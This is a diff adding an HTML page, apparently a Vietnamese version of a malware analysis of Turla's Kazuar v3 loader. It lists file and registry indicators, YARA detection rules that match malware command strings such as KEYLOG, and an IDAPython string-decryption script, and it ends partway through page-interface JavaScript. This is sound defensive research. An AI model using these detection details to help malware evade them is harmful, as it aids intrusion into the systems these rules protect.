+        <li><code>%LOCALAPPDATA%\Programs\HP\Printer\Drive\hpbprndiLOC.dll</code></li>
+        <li><code>%LOCALAPPDATA%\Programs\HP\Printer\Drive\jayb.dadk</code></li>
+        <li><code>%LOCALAPPDATA%\Programs\HP\Printer\Drive\kgjlj.sil</code></li>
+        <li><code>%LOCALAPPDATA%\Programs\HP\Printer\Drive\pkrfsu.ldy</code></li>
+        <li><code>C:\ProgramData\WindowsSupport\Packages\Drivers\jtjdypzmb.yqg</code></li>
+      </ul>
+    </li>
+    <li><strong>Windows Registry:</strong>
+      <ul>
+        <li><code>HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{D6BCEDD7-8E53-4769-9826-24954C975AAC}</code></li>
+        <li><code>HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{045CE7DB-2160-4067-BB86-0D54E20FA95D}</code></li>
+        <li><code>HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{5806CA31-7A57-4125-AC69-4D597BD5FE38}</code></li>
+        <li><code>HKEY_LOCAL_MACHINE\SOFTWARE\Classes\CLSID\{D6BCEDD7-8E53-4769-9826-24954C975AAC}</code></li>
+        <li><code>HKEY_LOCAL_MACHINE\SOFTWARE\Classes\CLSID\{045CE7DB-2160-4067-BB86-0D54E20FA95D}</code></li>
+        <li><code>HKEY_LOCAL_MACHINE\SOFTWARE\Classes\CLSID\{5806CA31-7A57-4125-AC69-4D597BD5FE38}</code></li>
+      </ul>
+    </li>
+  </ul>
+
+  <h2>Luật YARA (YARA rules)</h2>
+
+  <h3>Native Loader</h3>
+  <pre class="code-dark"><code><span class="tok-kw">import</span> <span class="tok-str">&quot;pe&quot;</span>
+
+<span class="tok-kw">rule</span> turla_kazuar_v3_native_loader {
+    <span class="tok-kw">meta</span>:
+        author = <span class="tok-str">&quot;Dominik Reichel&quot;</span>
+        description = <span class="tok-str">&quot;Detects Turla&#x27;s Kazuar v3 native loader&quot;</span>
+        date = <span class="tok-str">&quot;2026-01-12&quot;</span>
+        reference = <span class="tok-str">&quot;https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/&quot;</span>
+    <span class="tok-kw">strings</span>:
+        <span class="tok-reg">$a0</span> = <span class="tok-str">&quot;%d:%08X&quot;</span>
+        <span class="tok-reg">$a1</span> = <span class="tok-str">&quot;Software\\Classes\\&quot;</span> <span class="tok-kw">wide</span>
+        <span class="tok-reg">$b0</span> = {7B <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> 2D <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> 2D <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> 2D <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> 2D <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> ?? <span class="tok-num">00</span> <span class="tok-num">00</span> <span class="tok-num">00</span>}
+    <span class="tok-kw">condition</span>:
+        <span class="tok-fn">uint16</span>(<span class="tok-num">0</span>) == <span class="tok-num">0x5A4D</span> <span class="tok-kw">and</span> <span class="tok-fn">uint32</span>(<span class="tok-fn">uint32</span>(<span class="tok-num">0x3C</span>)) == <span class="tok-num">0x00004550</span> <span class="tok-kw">and</span>
+        <span class="tok-kw">all</span> <span class="tok-kw">of</span> (<span class="tok-reg">$a*</span>) <span class="tok-kw">and</span> <span class="tok-reg">#b0</span> &gt;= <span class="tok-num">3</span> <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;dbghelp.dll&quot;</span>, <span class="tok-str">&quot;SymInitialize&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;dbghelp.dll&quot;</span>, <span class="tok-str">&quot;SymCleanup&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;oleaut32.dll&quot;</span>, <span class="tok-str">&quot;SafeArrayAccessData&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;oleaut32.dll&quot;</span>, <span class="tok-str">&quot;SafeArrayUnaccessData&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;ole32.dll&quot;</span>, <span class="tok-str">&quot;StringFromCLSID&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;ole32.dll&quot;</span>, <span class="tok-str">&quot;CLSIDFromProgID&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;ole32.dll&quot;</span>, <span class="tok-str">&quot;CLSIDFromString&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;ole32.dll&quot;</span>, <span class="tok-str">&quot;CoUninitialize&quot;</span>)
+}</code></pre>
+
+  <h3>COM-Visible Assembly</h3>
+  <pre class="code-dark"><code><span class="tok-kw">import</span> <span class="tok-str">&quot;pe&quot;</span>
+
+<span class="tok-kw">rule</span> turla_kazuar_v3_com_visible_app {
+    <span class="tok-kw">meta</span>:
+        author = <span class="tok-str">&quot;Dominik Reichel&quot;</span>
+        description = <span class="tok-str">&quot;Detects Turla&#x27;s Kazuar v3 COM-visible application&quot;</span>
+        date = <span class="tok-str">&quot;2026-01-12&quot;</span>
+        reference = <span class="tok-str">&quot;https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/&quot;</span>
+    <span class="tok-kw">strings</span>:
+        <span class="tok-reg">$a0</span> = <span class="tok-str">&quot;GetDelegateForFunctionPointer&quot;</span>
+        <span class="tok-reg">$a1</span> = <span class="tok-str">&quot;StackFrame&quot;</span>
+        <span class="tok-reg">$a2</span> = <span class="tok-str">&quot;GuidAttribute&quot;</span>
+        <span class="tok-reg">$a3</span> = <span class="tok-str">&quot;ComVisibleAttribute&quot;</span>
+        <span class="tok-reg">$a4</span> = <span class="tok-str">&quot;ClassInterfaceAttribute&quot;</span>
+        <span class="tok-reg">$a5</span> = <span class="tok-str">&quot;UnmanagedFunctionPointerAttribute&quot;</span>
+        <span class="tok-reg">$a6</span> = <span class="tok-str">&quot;CompilerGeneratedAttribute&quot;</span>
+        <span class="tok-reg">$a7</span> = <span class="tok-str">&quot;System.Reflection&quot;</span>
+        <span class="tok-reg">$a8</span> = <span class="tok-str">&quot;CallingConvention&quot;</span>
+        <span class="tok-reg">$a9</span> = <span class="tok-str">&quot;TargetInvocationException&quot;</span>
+        <span class="tok-reg">$a10</span> = <span class="tok-str">&quot;get_InnerException&quot;</span>
+        <span class="tok-reg">$b0</span> = <span class="tok-str">&quot;ResourceManager&quot;</span>
+    <span class="tok-kw">condition</span>:
+        <span class="tok-fn">uint16</span>(<span class="tok-num">0</span>) == <span class="tok-num">0x5A4D</span> <span class="tok-kw">and</span> <span class="tok-fn">uint32</span>(<span class="tok-fn">uint32</span>(<span class="tok-num">0x3C</span>)) == <span class="tok-num">0x00004550</span> <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;mscoree.dll&quot;</span>, <span class="tok-str">&quot;_CorDllMain&quot;</span>) <span class="tok-kw">and</span>
+        <span class="tok-kw">all</span> <span class="tok-kw">of</span> (<span class="tok-reg">$a*</span>) <span class="tok-kw">and</span> <span class="tok-kw">filesize</span> &lt; <span class="tok-num">100KB</span> <span class="tok-kw">and</span> <span class="tok-kw">not</span> <span class="tok-reg">$b0</span>
+}</code></pre>
+
+  <h3>Kazuar v3 (<code>KERNEL</code>, <code>WORKER</code>, <code>BRIDGE</code>)</h3>
+  <pre class="code-dark"><code><span class="tok-kw">import</span> <span class="tok-str">&quot;pe&quot;</span>
+
+<span class="tok-kw">rule</span> turla_kazuar_v3 {
+    <span class="tok-kw">meta</span>:
+        author = <span class="tok-str">&quot;Dominik Reichel&quot;</span>
+        description = <span class="tok-str">&quot;Detects Turla&#x27;s KERNEL, WORKER and BRIDGE Kazuar v3&quot;</span>
+        date = <span class="tok-str">&quot;2026-01-12&quot;</span>
+        reference = <span class="tok-str">&quot;https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-loader/&quot;</span>
+    <span class="tok-kw">strings</span>:
+        <span class="tok-reg">$a0</span> = <span class="tok-str">&quot;FxResources.System.Buffers&quot;</span>
+        <span class="tok-reg">$a1</span> = <span class="tok-str">&quot;FxResources.System.Numerics.Vectors&quot;</span>
+        <span class="tok-reg">$a2</span> = <span class="tok-str">&quot;Google.Protobuf.Reflection&quot;</span>
+        <span class="tok-reg">$a3</span> = <span class="tok-str">&quot;Google.Protobuf.WellKnownTypes&quot;</span>
+        <span class="tok-reg">$a4</span> = <span class="tok-str">&quot;Microsoft.CodeAnalysis&quot;</span>
+        <span class="tok-reg">$a5</span> = <span class="tok-str">&quot;System.Diagnostics.CodeAnalysis&quot;</span>
+        <span class="tok-reg">$a6</span> = <span class="tok-str">&quot;System.Runtime.InteropServices&quot;</span>
+        <span class="tok-reg">$b0</span> = <span class="tok-str">&quot;RequestElection&quot;</span>
+        <span class="tok-reg">$b1</span> = <span class="tok-str">&quot;LeaderShutdown&quot;</span>
+        <span class="tok-reg">$b2</span> = <span class="tok-str">&quot;ClientAnnouncement&quot;</span>
+        <span class="tok-reg">$b3</span> = <span class="tok-str">&quot;LeaderAnnouncement&quot;</span>
+        <span class="tok-reg">$b4</span> = <span class="tok-str">&quot;Silence&quot;</span>
+        <span class="tok-reg">$c0</span> = <span class="tok-str">&quot;ExchangeWebServices&quot;</span>
+        <span class="tok-reg">$c1</span> = <span class="tok-str">&quot;WebSocket&quot;</span>
+        <span class="tok-reg">$c2</span> = <span class="tok-str">&quot;HTTP&quot;</span>
+        <span class="tok-reg">$d0</span> = <span class="tok-str">&quot;AUTOS&quot;</span>
+        <span class="tok-reg">$d1</span> = <span class="tok-str">&quot;GET_CONFIG&quot;</span>
+        <span class="tok-reg">$d2</span> = <span class="tok-str">&quot;PEEP&quot;</span>
+        <span class="tok-reg">$d3</span> = <span class="tok-str">&quot;CHECK&quot;</span>
+        <span class="tok-reg">$d4</span> = <span class="tok-str">&quot;KEYLOG&quot;</span>
+        <span class="tok-reg">$d5</span> = <span class="tok-str">&quot;SYN&quot;</span>
+        <span class="tok-reg">$d6</span> = <span class="tok-str">&quot;TASK_RESULT&quot;</span>
+        <span class="tok-reg">$d7</span> = <span class="tok-str">&quot;CHECK_RESULT&quot;</span>
+        <span class="tok-reg">$d8</span> = <span class="tok-str">&quot;CONFIG&quot;</span>
+        <span class="tok-reg">$d9</span> = <span class="tok-str">&quot;SEND&quot;</span>
+        <span class="tok-reg">$d10</span> = <span class="tok-str">&quot;TASK_KILL&quot;</span>
+        <span class="tok-reg">$d11</span> = <span class="tok-str">&quot;SEND_RESULT&quot;</span>
+        <span class="tok-reg">$d12</span> = <span class="tok-str">&quot;TASK&quot;</span>
+    <span class="tok-kw">condition</span>:
+        <span class="tok-fn">uint16</span>(<span class="tok-num">0</span>) == <span class="tok-num">0x5A4D</span> <span class="tok-kw">and</span> <span class="tok-fn">uint32</span>(<span class="tok-fn">uint32</span>(<span class="tok-num">0x3C</span>)) == <span class="tok-num">0x00004550</span> <span class="tok-kw">and</span>
+        <span class="tok-fn">pe.imports</span>(<span class="tok-str">&quot;mscoree.dll&quot;</span>, <span class="tok-str">&quot;_CorExeMain&quot;</span>) <span class="tok-kw">and</span>
+        (
+            ( <span class="tok-num">4</span> <span class="tok-kw">of</span> (<span class="tok-reg">$a*</span>) <span class="tok-kw">and</span> <span class="tok-num">2</span> <span class="tok-kw">of</span> (<span class="tok-reg">$b*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-num">5</span> <span class="tok-kw">of</span> (<span class="tok-reg">$a*</span>) <span class="tok-kw">and</span> <span class="tok-kw">all</span> <span class="tok-kw">of</span> (<span class="tok-reg">$c*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-num">5</span> <span class="tok-kw">of</span> (<span class="tok-reg">$a*</span>) <span class="tok-kw">and</span> <span class="tok-num">9</span> <span class="tok-kw">of</span> (<span class="tok-reg">$d*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-num">2</span> <span class="tok-kw">of</span> (<span class="tok-reg">$b*</span>) <span class="tok-kw">and</span> <span class="tok-num">2</span> <span class="tok-kw">of</span> (<span class="tok-reg">$c*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-num">2</span> <span class="tok-kw">of</span> (<span class="tok-reg">$b*</span>) <span class="tok-kw">and</span> <span class="tok-num">6</span> <span class="tok-kw">of</span> (<span class="tok-reg">$d*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-kw">all</span> <span class="tok-kw">of</span> (<span class="tok-reg">$b*</span>) ) <span class="tok-kw">or</span>
+            ( <span class="tok-num">10</span> <span class="tok-kw">of</span> (<span class="tok-reg">$d*</span>) )
+        )
+}</code></pre>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 5</span>
+  </div>
+</section>
+
+<!-- ==================== TRANG 6 ==================== -->
+<section id="pdf-page-6" class="pdf-page" data-page="6">
+  <div class="running-header">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Phụ lục — Kịch bản IDAPython</span>
+  </div>
+
+  <h2>Phụ lục (Appendix)</h2>
+
+  <h3>Kịch bản IDAPython giải mã chuỗi (IDAPython strings decryption script)</h3>
+
+  <pre class="code-dark"><code><span class="tok-cmt">&quot;&quot;&quot;</span>
+<span class="tok-cmt">Kịch bản IDA Python dùng để giải mã các chuỗi trong Kazuar v3 loader của Turla</span>
+<span class="tok-cmt">Sample SHA-256: 69908f05b436bd97baae56296bf9b9e734486516f9bb9938c2b8752e152315d4</span>
+<span class="tok-cmt">Đã kiểm thử trên IDA Pro 9.1</span>
+<span class="tok-cmt">&quot;&quot;&quot;</span>
+
+<span class="tok-kw">import</span> idautils
+<span class="tok-kw">import</span> idaapi
+<span class="tok-kw">import</span> idc
+<span class="tok-kw">from</span> dataclasses <span class="tok-kw">import</span> dataclass
+<span class="tok-kw">from</span> typing <span class="tok-kw">import</span> <span class="tok-type">Optional</span>
+<span class="tok-kw">from</span> enum <span class="tok-kw">import</span> <span class="tok-type">Enum</span>, <span class="tok-fn">auto</span>
+
+<span class="tok-kw">class</span> <span class="tok-type">Algorithm</span>(<span class="tok-type">Enum</span>):
+    ONE = <span class="tok-fn">auto</span>()
+    TWO = <span class="tok-fn">auto</span>()
+
+DECRYPTION_FUNCTIONS = [
+    (<span class="tok-type">Algorithm</span>.ONE, <span class="tok-num">0x1D4CBCA30</span>),
+    (<span class="tok-type">Algorithm</span>.ONE, <span class="tok-num">0x1D4CBC190</span>),
+    (<span class="tok-type">Algorithm</span>.TWO, <span class="tok-num">0x1D4CBC3E0</span>)
+]
+
+<span <span class="tok-kw">class</span>="tok-pp">@dataclass</span>
+<span class="tok-kw">class</span> <span class="tok-type">DecryptionData</span>:
+    encrypted_string_address: <span class="tok-type">Optional</span>[<span class="tok-type">str</span>] = <span class="tok-kw">None</span>
+    encrypted_string_length: <span class="tok-type">Optional</span>[<span class="tok-type">str</span>] = <span class="tok-kw">None</span>
+    key_1: <span class="tok-type">Optional</span>[<span class="tok-type">str</span>] = <span class="tok-kw">None</span>  <span class="tok-cmt"># Thuật toán 1</span>
+    key_2: <span class="tok-type">Optional</span>[<span class="tok-type">str</span>] = <span class="tok-kw">None</span>  <span class="tok-cmt"># Thuật toán 1</span>
+    key_3: <span class="tok-type">Optional</span>[<span class="tok-type">str</span>] = <span class="tok-kw">None</span>  <span class="tok-cmt"># Thuật toán 1</span>
+
+    <span class="tok-kw">def</span> is_complete(self, algo: <span class="tok-type">Algorithm</span>) -&gt; <span class="tok-type">bool</span>:
+        result = <span class="tok-kw">False</span>
+        <span class="tok-kw">if</span> algo == <span class="tok-type">Algorithm</span>.ONE:
+            result = <span class="tok-kw">None</span> <span class="tok-kw">not</span> <span class="tok-kw">in</span> (
+                self.encrypted_string_address,
+                self.encrypted_string_length,
+                self.key_1,
+                self.key_2,
+                self.key_3
+            )
+        <span class="tok-kw">elif</span> algo == <span class="tok-type">Algorithm</span>.TWO:
+            result = (self.encrypted_string_address <span class="tok-kw">is</span> <span class="tok-kw">not</span> <span class="tok-kw">None</span> <span class="tok-kw">and</span>
+                      self.encrypted_string_length <span class="tok-kw">is</span> <span class="tok-kw">not</span> <span class="tok-kw">None</span>)
+        <span class="tok-kw">return</span> result
+
+<span class="tok-kw">def</span> <span class="tok-fn">is_number</span>(str_num: <span class="tok-type">str</span>) -&gt; <span class="tok-type">bool</span>:
+    result = <span class="tok-kw">True</span>
+    <span class="tok-kw">try</span>:
+        <span class="tok-fn">float</span>(str_num)
+    <span class="tok-kw">except</span> <span class="tok-fn">ValueError</span>:
+        result = <span class="tok-kw">False</span>
+    <span class="tok-kw">return</span> result
+
+<span class="tok-kw">def</span> <span class="tok-fn">set_decompilation_comment</span>(comment: <span class="tok-type">str</span>, address: <span class="tok-type">int</span>) -&gt; <span class="tok-kw">None</span>:
+<span class="tok-cmt">    # Tham khảo và điều chỉnh từ:</span>
+<span class="tok-cmt">    # https://github.com/GDATAAdvancedAnalytics/IDA-Python/blob/master/Trickbot/stringDecryption.py#L104</span>
+    cfunc = idaapi.decompile(address)
+    eamap = cfunc.get_eamap()
+    decomp_obj_address = eamap[address][<span class="tok-num">0</span>].ea
+    tl = idaapi.treeloc_t()
+    tl.ea = decomp_obj_address
+    comment_set = <span class="tok-kw">False</span>
+    <span class="tok-kw">for</span> itp <span class="tok-kw">in</span> <span class="tok-fn">range</span>(idaapi.ITP_SEMI, idaapi.ITP_COLON):
+        tl.itp = itp
+        cfunc.set_user_cmt(tl, comment)
+        cfunc.save_user_cmts()
+        _ = cfunc.__str__()
+        <span class="tok-kw">if</span> <span class="tok-kw">not</span> cfunc.has_orphan_cmts():
+            comment_set = <span class="tok-kw">True</span>
+            cfunc.save_user_cmts()
+            <span class="tok-kw">break</span>
+        cfunc.del_orphan_cmts()
+    <span class="tok-kw">if</span> <span class="tok-kw">not</span> comment_set:
+        <span class="tok-fn">print</span>(<span class="tok-str">f&#x27;[-] Please set {comment} to line {hex(int(address))} manually&#x27;</span>)
+
+<span class="tok-kw">def</span> <span class="tok-fn">decrypt</span>(data: <span class="tok-type">DecryptionData</span>, algo: <span class="tok-type">Algorithm</span>) -&gt; <span class="tok-type">str</span>:
+    result = <span class="tok-str">&#x27;&#x27;</span>
+    encrypted_string = idc.get_bytes(<span class="tok-type">int</span>(data.encrypted_string_address, <span class="tok-num">16</span>), <span class="tok-type">int</span>(data.encrypted_string_length, <span class="tok-num">16</span>))
+    <span class="tok-kw">if</span> algo == <span class="tok-type">Algorithm</span>.ONE:
+        k1, k2, k3 = (<span class="tok-fn">bytes.fromhex</span>(<span class="tok-fn">getattr</span>(data, <span class="tok-str">f&#x27;key_{i}&#x27;</span>))[<span class="tok-num">0</span>] <span class="tok-kw">for</span> i <span class="tok-kw">in</span> <span class="tok-fn">range</span>(<span class="tok-num">1</span>, <span class="tok-num">4</span>))
+        <span class="tok-kw">for</span> x <span class="tok-kw">in</span> <span class="tok-fn">range</span>(<span class="tok-fn">len</span>(encrypted_string)):
+            k3 = k2 + (k1 * k3 &amp; <span class="tok-num">0xFF</span>) &amp; <span class="tok-num">0xFF</span>
+            xored = k3 ^ encrypted_string[x]
+            result += <span class="tok-fn">chr</span>(xored)
+    <span class="tok-kw">elif</span> algo == <span class="tok-type">Algorithm</span>.TWO:
+        k1 = <span class="tok-num">0x8B5AA471</span>
+        k2 = <span class="tok-num">0x19660D</span>
+        k3 = <span class="tok-num">0x3C6EF35F</span>
+        <span class="tok-kw">for</span> x <span class="tok-kw">in</span> <span class="tok-fn">range</span>(<span class="tok-fn">len</span>(encrypted_string)):
+            <span class="tok-kw">if</span> (x &amp; <span class="tok-num">3</span>) == <span class="tok-num">0</span>:
+                k1 = (k3 + (k2 * k1)) &amp; <span class="tok-num">0xFFFFFFFF</span>
+            xor_key = (k1 &gt;&gt; ((x &amp; <span class="tok-num">3</span>) &lt;&lt; <span class="tok-num">3</span>)) &amp; <span class="tok-num">0xFF</span>
+            xored = xor_key ^ encrypted_string[x]
+            result += <span class="tok-fn">chr</span>(xored)
+    <span class="tok-kw">return</span> result
+
+<span class="tok-kw">def</span> <span class="tok-fn">normalize_operand</span>(value: <span class="tok-type">str</span>) -&gt; <span class="tok-type">str</span>:
+    result = value.removesuffix(<span class="tok-str">&#x27;h&#x27;</span>).lstrip(<span class="tok-str">&#x27;0&#x27;</span>) <span class="tok-kw">or</span> <span class="tok-str">&#x27;0&#x27;</span>
+    <span class="tok-kw">return</span> result[-<span class="tok-num">2</span>:].zfill(<span class="tok-num">2</span>)
+
+<span class="tok-kw">def</span> <span class="tok-fn">assign_if_empty</span>(attr_name: <span class="tok-type">str</span>, value: <span class="tok-type">str</span>) -&gt; <span class="tok-type">bool</span>:
+    <span class="tok-kw">if</span> <span class="tok-kw">not</span> <span class="tok-fn">getattr</span>(df_obj, attr_name):
+        <span class="tok-fn">setattr</span>(df_obj, attr_name, <span class="tok-fn">normalize_operand</span>(value))
+        <span class="tok-kw">return</span> <span class="tok-kw">True</span>
+    <span class="tok-kw">return</span> <span class="tok-kw">False</span>
+
+<span class="tok-kw">for</span> algorithm, decryption_function <span class="tok-kw">in</span> DECRYPTION_FUNCTIONS:
+    xrefs = idautils.CodeRefsTo(decryption_function, <span class="tok-num">1</span>)
+    <span class="tok-kw">for</span> ref <span class="tok-kw">in</span> xrefs:
+        current_instruction = ida_ua.insn_t()
+        ea = <span class="tok-fn">prev_head</span>(ref)
+        df_obj = <span class="tok-type">DecryptionData</span>()
+        <span class="tok-kw">while</span> <span class="tok-kw">True</span>:
+            ida_ua.decode_insn(current_instruction, ea)
+            mnemonic = current_instruction.get_canon_mnem()
+            operand_1 = idc.print_operand(ea, <span class="tok-num">0</span>)
+            operand_2 = idc.print_operand(ea, <span class="tok-num">1</span>)
+
+            <span class="tok-kw">if</span> mnemonic == <span class="tok-str">&#x27;lea&#x27;</span> <span class="tok-kw">and</span> operand_1 == <span class="tok-str">&#x27;rcx&#x27;</span> <span class="tok-kw">and</span> operand_2.startswith(<span class="tok-str">&#x27;unk_&#x27;</span>):
+                <span class="tok-kw">if</span> <span class="tok-kw">not</span> df_obj.encrypted_string_address:
+                    df_obj.encrypted_string_address = operand_2.removeprefix(<span class="tok-str">&#x27;unk_&#x27;</span>)
+            <span class="tok-kw">elif</span> algorithm == <span class="tok-type">Algorithm</span>.ONE <span class="tok-kw">and</span> mnemonic == <span class="tok-str">&#x27;mov&#x27;</span>:
+                <span class="tok-kw">if</span> operand_1 == <span class="tok-str">&#x27;r8d&#x27;</span> <span class="tok-kw">and</span> <span class="tok-kw">not</span> df_obj.encrypted_string_length:
+                    df_obj.encrypted_string_length = <span class="tok-fn">normalize_operand</span>(operand_2)
+                <span class="tok-kw">elif</span> operand_1 == <span class="tok-str">&#x27;r9d&#x27;</span> <span class="tok-kw">and</span> <span class="tok-kw">not</span> df_obj.key_1:
+                    df_obj.key_1 = <span class="tok-fn">normalize_operand</span>(operand_2)
+                <span class="tok-kw">elif</span> operand_1.startswith((<span class="tok-str">&#x27;dword ptr [rsp+&#x27;</span>, <span class="tok-str">&#x27;[rsp+&#x27;</span>)) <span class="tok-kw">and</span> (
+                    operand_2.endswith(<span class="tok-str">&#x27;h&#x27;</span>) <span class="tok-kw">or</span> <span class="tok-fn">is_number</span>(operand_2)):
+                    <span class="tok-kw">if</span> <span class="tok-kw">not</span> <span class="tok-fn">assign_if_empty</span>(<span class="tok-str">&#x27;key_2&#x27;</span>, operand_2):
+                        <span class="tok-fn">assign_if_empty</span>(<span class="tok-str">&#x27;key_3&#x27;</span>, operand_2)
+            <span class="tok-kw">elif</span> algorithm == <span class="tok-type">Algorithm</span>.TWO <span class="tok-kw">and</span> mnemonic == <span class="tok-str">&#x27;mov&#x27;</span>:
+                <span class="tok-kw">if</span> operand_1 == <span class="tok-str">&#x27;edx&#x27;</span> <span class="tok-kw">and</span> <span class="tok-kw">not</span> df_obj.encrypted_string_length:
+                    df_obj.encrypted_string_length = <span class="tok-fn">normalize_operand</span>(operand_2)
+
+            <span class="tok-kw">if</span> df_obj.is_complete(algorithm):
+                <span class="tok-kw">break</span>
+            ea = <span class="tok-fn">prev_head</span>(ea)
+
+        decrypted_string = <span class="tok-fn">decrypt</span>(df_obj, algorithm)
+        <span class="tok-fn">set_decompilation_comment</span>(decrypted_string, ref)
+        <span class="tok-fn">print</span>(<span class="tok-str">f&#x27;{hex(ref)}: {decrypted_string}&#x27;</span>)</code></pre>
+
+  <div class="page-footer">
+    <span>COMmand &amp; Evade: Kazuar v3 Loader của Turla</span>
+    <span>Trang 6</span>
+  </div>
+</section>
+
+<div id="rsfv-img-lightbox" class="rsfv-lightbox" data-reader-shell="lightbox" aria-hidden="true">
+    <img alt="">
+    <div class="rsfv-lightbox-cap"></div>
+</div>
+<script data-reader-shell="script">
+(function () {
+    var THEME_KEY = 'kaiversus-cybersec-theme';
+    var WIDTH_KEY = 'kaiversus-cybersec-width';
+    var SIDEBAR_KEY = 'kaiversus-cybersec-sidebar';
+
+    var isLayout = !!document.querySelector('.pdf-page');
+    if (isLayout) document.body.classList.add('rsfv-layout-mode');
+
+    /* Theme Switcher (Light / Sepia / Dark) */
+    var themeBtns = document.querySelectorAll('.rsfv-toolbar [data-set-theme]');
+    function applyTheme(t, persist) {
+        if (t !== 'light' && t !== 'sepia' && t !== 'dark') t = 'light';
+        if (t === 'light') document.body.removeAttribute('data-theme');
+        else document.body.setAttribute('data-theme', t);
+        themeBtns.forEach(function (b) { b.classList.toggle('active', b.getAttribute('data-set-theme') === t); });
+        if (persist) {
+            try { localStorage.setItem(THEME_KEY, t); } catch (e) {}
+        }
+    }
+    themeBtns.forEach(function (b) { b.addEventListener('click', function () { applyTheme(b.getAttribute('data-set-theme'), true); }); });
+    try {
+        var savedTheme = localStorage.getItem(THEME_KEY);
+        if (savedTheme) applyTheme(savedTheme, false);
+    } catch (e) {}
+
+    /* Width Control (1-column mode only) */
+    var decBtn = document.getElementById('rsfv-width-dec');
+    var incBtn = document.getElementById('rsfv-width-inc');
+    var valBtn = document.getElementById('rsfv-width-reset');
+    if (!isLayout && decBtn && incBtn && valBtn) {
+        var MIN_W = 480, MAX_W = 1400, STEP_W = 20, defaultW = 740, currentW = defaultW;
+        function applyWidth(w, persist) {
+            var clamped = Math.max(MIN_W, Math.min(MAX_W, Math.round(w)));
+            currentW = clamped;
+            if (clamped === defaultW) document.body.style.removeProperty('max-width');
+            else document.body.style.maxWidth = clamped + 'px';
+            valBtn.textContent = clamped + 'px';
+            decBtn.disabled = (clamped <= MIN_W);
+            incBtn.disabled = (clamped >= MAX_W);
+            if (persist) {
+                try {
+                    if (clamped === defaultW) localStorage.removeItem(WIDTH_KEY);
+                    else localStorage.setItem(WIDTH_KEY, String(clamped));
+                } catch (e) {}
+            }
+        }
+        try {
+            var savedW = parseInt(localStorage.getItem(WIDTH_KEY), 10);
+            if (!isNaN(savedW) && savedW >= MIN_W && savedW <= MAX_W) currentW = savedW;
+        } catch (e) {}
+        applyWidth(currentW, false);
+        decBtn.addEventListener('click', function () { applyWidth(currentW - STEP_W, true); });
+        incBtn.addEventListener('click', function () { applyWidth(currentW + STEP_W, true); });
+        valBtn.addEventListener('click', function () { applyWidth(defaultW, true); });
+    }
+
+    /* Sticky Left Sidebar Table of Contents + Scrollspy */
+    var sidebar = document.getElementById('rsfv-sidebar');
+    var tocList = document.getElementById('rsfv-sidebar-list');
+    var toggleBtn = document.getElementById('rsfv-sidebar-toggle');
+    var closeBtn = document.getElementById('rsfv-sidebar-close');
+    var backdrop = document.getElementById('rsfv-backdrop');
+    var tocTargets = [];
+    var tocLinks = [];
+
+    function setSidebarOpen(open, persist) {
+        document.body.classList.toggle('rsfv-sidebar-open', !!open);
+        if (toggleBtn) toggleBtn.classList.toggle('active', !!open);
+        if (persist && window.innerWidth >= 1160) {
+            try { localStorage.setItem(SIDEBAR_KEY, open ? '1' : '0'); } catch (e) {}
+        }
+    }
+
+    if (sidebar && tocList) {
+        var selector = isLayout ? '.pdf-page h1, .pdf-page h2, .pdf-page h3' : 'article h1, article h2, article h3, main h1, main h2, main h3';
+        var rawHeads = Array.prototype.slice.call(document.querySelectorAll(selector));
+        if (!rawHeads.length) rawHeads = Array.prototype.slice.call(document.querySelectorAll('h1, h2, h3'));
+        var filtered = rawHeads.filter(function (h) {
+            if (h.closest('#rsfv-sidebar') || h.closest('.running-header')) return false;
+            return (h.textContent || '').trim().length > 0;
+        });
+
+        if (filtered.length > 0) {
+            filtered.forEach(function (h, i) {
+                if (!h.id) h.id = 'rsfv-sec-' + (i + 1);
